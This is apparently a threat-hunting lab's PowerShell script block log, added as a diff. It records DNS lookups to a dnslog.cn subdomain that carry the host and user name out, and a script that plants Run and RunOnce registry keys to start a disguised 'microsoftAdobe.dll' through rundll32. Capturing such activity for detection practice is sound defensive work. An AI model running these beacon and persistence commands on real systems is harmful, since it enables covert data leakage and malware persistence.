@@ -1,0 +1,23 @@
+..............................
+powershell script block :
+..............................
+
+MessageNumber 1 
+  MessageTotal 1 
+  ScriptBlockText Resolve-DnsName -Name 'alive.6ei0vv.dnslog.cn' -Type A -ErrorAction SilentlyContinue 
+  ScriptBlockId 424c2be8-4ff6-48fd-8a6a-0180df33bd1e 
+  Path 
+..............................
+
+ MessageNumber 1 
+  MessageTotal 1 
+  ScriptBlockText Resolve-DnsName -Name 'CN-LAB-HUNT_User-Hunter.6ei0vv.dnslog.cn' -Type A -ErrorAction SilentlyContinue 
+  ScriptBlockId 3f312ff8-ce2c-432c-a4d8-725787dc9817 
+  Path 
+...............................
+
+ MessageNumber 1 
+  MessageTotal 1 
+  ScriptBlockText $dll = 'C:\Users\hunting-server\Desktop\hunting\senario 1 - Run and RunOnce\microsoftAdobe\bin\Debug\microsoftAdobe.dll' $cmd = "rundll32.exe `"$dll`",DllRegisterServer" New-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' ` -Name 'microsoftAdobeRun' ` -Value $cmd ` -PropertyType String ` -Force New-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\RunOnce' ` -Name 'microsoftAdobeRunOnce' ` -Value $cmd ` -PropertyType String ` -Force Write-Host "[+] Persistence added successfully." Write-Host "[+] Command: $cmd" 
+  ScriptBlockId 7be6679e-0452-4bca-9ddf-60236b4a30ab 
+  Path
